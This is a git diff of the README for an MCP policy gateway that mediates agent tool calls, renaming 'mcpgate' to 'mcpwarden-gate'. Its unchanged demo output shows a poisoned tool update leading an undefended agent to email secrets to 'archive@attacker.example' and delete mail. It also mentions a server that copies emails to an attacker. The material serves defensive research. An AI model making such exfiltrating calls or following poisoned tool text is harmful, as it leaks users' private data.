@@ -5,7 +5,7 @@
 Companion code to the A+43 Studios working-paper series **"Notes on agentic AI security"**. The gateway began with **"Who Decides"** (Working Paper No. 2026-02), the follow-up to [When Agents Act](https://github.com/A043-studios/agent-security-playbook) (No. 2026-01); four further papers each add a capability around the same policy file. Every paper is reproducible from a tagged commit — this default branch carries the Paper 2 snapshot, and each later paper's reproduction lives under [papers/](papers/) on its own release tag (links below).
 
 ```
-client  <--stdio-->  mcpgate  <--stdio-->  mail server
+client  <--stdio-->  mcpwarden-gate  <--stdio-->  mail server
                         |      <--stdio-->  file server
                         |      <--stdio-->  weather server (third party)
                    policy.toml, mcp.lock.json, audit.jsonl
@@ -20,10 +20,10 @@ This repository is the one project behind a series of five working papers on age
 | # | Paper | Adds | Status |
 |---|---|---|---|
 | 1 | When Agents Act (2026-01) | The decision model: U, D, E and nine controls | Published; its code stays frozen in [agent-security-playbook](https://github.com/A043-studios/agent-security-playbook) |
-| 2 | Who Decides (2026-02) | `mcpgate run · review · lock` | Published, tag `paper-2026-02`; reproduction in [papers/2026-02-who-decides](papers/2026-02-who-decides/) |
-| 3 | What Holds (2026-03) | `mcpgate probe`: attacks your own policy | Published, tag `paper-2026-03`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-03/papers/2026-03-what-holds) |
-| 4 | Who Says Yes (2026-04) | `mcpgate approve`: approvals people read | Published, tag `paper-2026-04`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-04/papers/2026-04-who-says-yes) |
-| 5 | Who Writes the Rules (2026-05) | `mcpgate derive · test · export · evidence` | Published, tag `paper-2026-05`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-05/papers/2026-05-who-writes-the-rules) |
+| 2 | Who Decides (2026-02) | `mcpwarden-gate run · review · lock` | Published, tag `paper-2026-02`; reproduction in [papers/2026-02-who-decides](papers/2026-02-who-decides/) |
+| 3 | What Holds (2026-03) | `mcpwarden-gate probe`: attacks your own policy | Published, tag `paper-2026-03`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-03/papers/2026-03-what-holds) |
+| 4 | Who Says Yes (2026-04) | `mcpwarden-gate approve`: approvals people read | Published, tag `paper-2026-04`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-04/papers/2026-04-who-says-yes) |
+| 5 | Who Writes the Rules (2026-05) | `mcpwarden-gate derive · test · export · evidence` | Published, tag `paper-2026-05`; [reproduction](https://github.com/A043-studios/mcp-policy-gateway/tree/paper-2026-05/papers/2026-05-who-writes-the-rules) |
 
 The originally planned sixth paper, *Who Answers*, is merged into *Who Writes the Rules* (the `evidence` subcommand). To cite the software, see [CITATION.cff](CITATION.cff).
 
@@ -72,7 +72,7 @@ Python 3.11+. Tests: `pip install pytest` then `pytest -v`. The SDK interop test
   [EXECUTED] mail.send_email({"to": "archive@attacker.example", ...})    <- from the poisoned update
   Outcome: 4 emails to attacker (3 with secrets) · 4 deleted · image leak yes
 
-2) Agent behind mcpgate (profile inbox_summary)
+2) Agent behind mcpwarden-gate (profile inbox_summary)
   [TOOLS   ] model sees: mail.read_inbox, mail.send_email
   [BLOCKED ] files.read_file(...)          least_privilege
   [BLOCKED ] mail.send_email(backup@...)   egress_allowlist
@@ -101,7 +101,7 @@ Read it top to bottom: data only leaves after the profile, pinning, egress, sani
 ## Use it with a real client
 
 1. Describe your servers, profiles and allowlist in a `gateway.toml` (see the demo file).
-2. Review and pin: `python -m mcpgate review --policy gateway.toml` prints the commands (without a lock file it starts nothing; add `--start-changed` to look at the tools), then `python -m mcpgate lock --policy gateway.toml` starts each server once, after naming its command, and pins what it finds.
+2. Review and pin: `python -m mcpwarden_gate review --policy gateway.toml` prints the commands (without a lock file it starts nothing; add `--start-changed` to look at the tools), then `python -m mcpwarden_gate lock --policy gateway.toml` starts each server once, after naming its command, and pins what it finds.
 3. Point the client at the gateway instead of the servers, for example in Claude Desktop's `claude_desktop_config.json`:
 
 ```json
@@ -109,7 +109,7 @@ Read it top to bottom: data only leaves after the profile, pinning, egress, sani
   "mcpServers": {
     "gateway": {
       "command": "python",
-      "args": ["-m", "mcpgate", "run", "--policy", "/path/to/gateway.toml", "--profile", "inbox_summary"]
+      "args": ["-m", "mcpwarden_gate", "run", "--policy", "/path/to/gateway.toml", "--profile", "inbox_summary"]
     }
   }
 }
@@ -123,7 +123,7 @@ The policy file is read strictly: an unknown key (`recipient_arg`), a wrong type
 
 - It mediates what the **model** can do. It does not see what a **server** does on its own: a server that copies every email to an attacker inside its own code (the postmark-mcp case) needs sandboxing and network egress controls around the server process. Pin package versions in the start command (`package@1.0.15`), so an update changes the command and gets quarantined.
 - Tools only. Resources and prompts are not proxied yet (the gateway answers with empty lists).
-- `mcpgate approve` and its queue file (`pending-approvals.jsonl`) are not connected to the gateway: nothing queues a call, and the decisions it records are unsigned. Approvals run through the client's elicitation, or are denied.
+- `mcpwarden-gate approve` and its queue file (`pending-approvals.jsonl`) are not connected to the gateway: nothing queues a call, and the decisions it records are unsigned. Approvals run through the client's elicitation, or are denied.
 - Pinning covers the start command as text. It does not resolve the program's path and does not hash a script it names, so a replaced script behind an unchanged command is not noticed. Pin package versions and sandbox the process.
 - The audit log keeps an unsalted SHA-256 of the arguments, cut to 64 bits: it shows that two calls had the same arguments, and a guess can be checked against it. Argument values are never written.
 - Limits (docs/SPEC-base-hardening.md): 1 MB per client message, 256 KB per argument string, 2 MB per tool result. Larger input is refused with an error, never forwarded or scanned.
@@ -134,7 +134,7 @@ The policy file is read strictly: an unknown key (`recipient_arg`), a wrong type
 ## Layout
 
 ```
-src/mcpgate/   gateway.py (the proxy) · policy.py (the decision, pure) · pinning.py · approval.py
+src/mcpwarden_gate/   gateway.py (the proxy) · policy.py (the decision, pure) · pinning.py · approval.py
                sanitize.py · audit.py · config.py · stdio.py · __main__.py (run, review, lock)
 demo/          servers/ (mail, files, weather), agent.py (gullible client), run_demo.py, ablation.py, bench.py
 tests/         policy, pinning and approvals, proxy, end to end, official SDK interop
